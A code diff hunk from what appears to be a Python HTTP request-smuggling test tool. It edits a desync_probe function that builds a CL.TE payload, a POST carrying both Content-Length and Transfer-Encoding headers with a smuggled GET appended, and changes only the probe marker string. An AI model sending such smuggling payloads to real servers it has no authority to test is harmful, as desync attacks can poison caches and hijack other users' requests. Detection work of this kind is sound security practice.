@@ -60,7 +60,7 @@ import socket, time
 # Ambiguous framing: front end trusts Content-Length, backend honours
 # Transfer-Encoding. The response you did not send is the desync signal.
 def desync_probe(target, path="/"):
-    smuggled = f"GET {path} HTTP/1.1\r\nHost: {target}\r\nX-Probe: alphacode\r\n\r\n"
+    smuggled = f"GET {path} HTTP/1.1\r\nHost: {target}\r\nX-Probe: megacode\r\n\r\n"
     body_len = len(smuggled)
     payload = (f"POST / HTTP/1.1\r\nHost: {target}\r\nContent-Length: {body_len}\r\n"
                f"Transfer-Encoding: chunked\r\n\r\n{body_len:x}\r\n").encode() + smuggled.encode() + b"\r\n0\r\n\r\n"
